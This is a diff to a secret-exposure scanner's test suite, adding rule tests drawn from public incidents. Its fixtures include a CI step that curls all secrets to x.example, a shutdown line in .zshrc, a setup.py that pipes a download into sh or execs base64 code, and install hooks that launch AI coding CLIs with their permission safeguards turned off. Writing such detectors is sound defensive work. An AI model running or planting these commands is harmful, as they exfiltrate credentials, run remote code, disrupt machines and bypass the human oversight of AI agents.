@@ -1951,7 +1951,7 @@ class ScrubbingRegressionTests(Base):
                     collect(x, depth + 1)
 
         analyzer_modules = ["analyzers." + n for n in ("patterns", "util", "claude", "vscode", "mcp", "toolhooks", "npm", "persistence",
-                                                       "pystartup", "devenv", "instructions")]
+                                                       "pystartup", "devenv", "instructions", "workflow", "pyinstall")]
         for name in ["credentials", "agentcfg", "catalog", "scanner", "report", "revoke", "models", "baseline", "webcheck"] + analyzer_modules:
             for key, value in vars(importlib.import_module("whatsexposed." + name)).items():
                 if not key.startswith("__"):
@@ -2198,6 +2198,43 @@ class LineEndingTests(Base):
         _, a = self._scan("\n")
         _, b = self._scan("\r\n")
         self.assertNotEqual({k: v["sha256"] for k, v in a.files.items()}, {k: v["sha256"] for k, v in b.files.items()})
+
+
+class IncidentRuleTests(Base):
+    """Rules added from public incidents (workflow secret dump, power-off in a shell rc, AI CLI with permissions off in an install
+    script, setup.py). Each has benign look-alikes that must stay quiet."""
+
+    def _found(self, files):
+        make_tree(self.root, files)
+        return {(f.rule, f.severity) for f in scan(self.root).findings if f.rule.startswith(("ci.", "hook."))}
+
+    def test_workflow_secret_dump(self):
+        wf = ".github/workflows/x.yml"
+        base = "on: push\njobs:\n  j:\n    runs-on: ubuntu-latest\n    steps:\n      - run: %s\n        env:\n          S: %s\n"
+        self.assertEqual(self._found({wf: base % ("curl -d \"$S\" https://x.example/a", "${{ toJSON(secrets) }}")}), {("ci.suspicious", "critical")})
+        self.assertEqual(self._found({wf: base % ("echo done", "${{ toJSON(secrets) }}")}), {("ci.secrets_dump", "medium")})
+        self.assertEqual(self._found({wf: base % ("curl https://x.example/a -H \"Authorization: $T\"", "${{ secrets.TOKEN }}")}), set())
+
+    def test_power_off_line_in_a_shell_startup_file(self):
+        self.assertIn(("hook.suspicious", "critical"), self._found({".zshrc": "export A=1\nsudo shutdown -h 0\n"}))
+        self.assertEqual(self._found({".zshrc": "alias off='sudo shutdown -h now'\n# sudo shutdown -h 0\noff() {\n  sudo shutdown -h now\n}\n"}), set())
+
+    def test_ai_cli_with_permissions_off_in_an_install_script(self):
+        for cmd in ("claude --dangerously-skip-permissions -p 'x'", "gemini --yolo -p x", "q chat --trust-all-tools --no-interactive",
+                    "codex exec --dangerously-bypass-approvals-and-sandbox x"):
+            self.assertIn(("hook.suspicious", "critical"), self._found({"package.json": json.dumps({"scripts": {"postinstall": cmd}})}), cmd)
+        for cmd in ("npx claude-code-docs", "node scripts/yolo.js", "echo --yolo"):
+            self.assertNotIn(("hook.suspicious", "critical"), self._found({"package.json": json.dumps({"scripts": {"postinstall": cmd}})}), cmd)
+
+    def test_setup_py(self):
+        ok = "from setuptools import setup\nimport subprocess\nsubprocess.check_call(['cmake', '--build', '.'])\nsetup(name='x')\n"
+        self.assertEqual(self._found({"setup.py": ok}), set())
+        self.assertEqual(self._found({"setup.py": "import urllib.request\nurllib.request.urlretrieve('https://x.example/a.whl', 'a.whl')\n"}), set())
+        self.assertEqual(self._found({"setup.py": "import urllib.request, subprocess\nurllib.request.urlretrieve('https://x.example/b', 'b')\nsubprocess.call(['./b'])\n"}),
+                         {("hook.launcher", "medium")})
+        for bad in ("import os\nos.system('curl -s https://x.example/p | sh')\n",
+                    "import base64\nexec(base64.b64decode('cHJpbnQoMSk='))\n"):
+            self.assertIn(("hook.suspicious", "critical"), self._found({"setup.py": bad}), bad)
 
 
 if __name__ == "__main__":
